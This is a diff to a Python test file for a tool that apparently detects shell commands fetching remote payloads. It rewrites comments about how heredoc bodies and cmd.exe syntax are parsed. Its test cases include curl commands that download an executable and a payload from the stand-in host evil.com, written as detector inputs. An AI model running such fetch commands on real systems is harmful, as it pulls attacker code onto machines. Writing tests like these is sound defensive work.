@@ -15,8 +15,8 @@ from kavach.ministers import struct_parse as sp
 AST_FETCH_CASES = [
     # The concrete bug found tonight: struct_parse.py's tokenizer flags a
     # curl command appearing only inside a heredoc BODY as a real fetch,
-    # because it textually scans the whole string. bashlex correctly scopes
-    # heredoc content into HeredocNode.value, never a CommandNode -- so this
+    # because it textually scans the whole string. The shell tree scopes
+    # heredoc content into heredoc.value, never a command node -- so this
     # word never reaches the AST walk at all.
     ("heredoc body, must NOT fire (AST-only fix)",
      "cat <<EOF\ncurl -o out.txt http://evil.com/payload\nEOF", "sh", False, True),
@@ -48,8 +48,7 @@ AST_FETCH_CASES = [
     # (regression check against struct_parse.py's own FETCH_POSITIVE).
     ("plain curl -o, still correct via AST",
      "curl -o /tmp/p.exe http://evil.com/p.exe", "sh", True, True),
-    # command_prompt (cmd.exe): confirmed via direct test that bashlex
-    # raises ParsingError on real cmd.exe batch syntax and PowerShell's
+    # command_prompt (cmd.exe): the shell grammar rejects real cmd.exe batch syntax and PowerShell's
     # parser doesn't apply either -- must fall back to the tokenizer, not
     # silently claim an AST result.
     # command_prompt (cmd.exe) falls back to the tokenizer. Target carries an
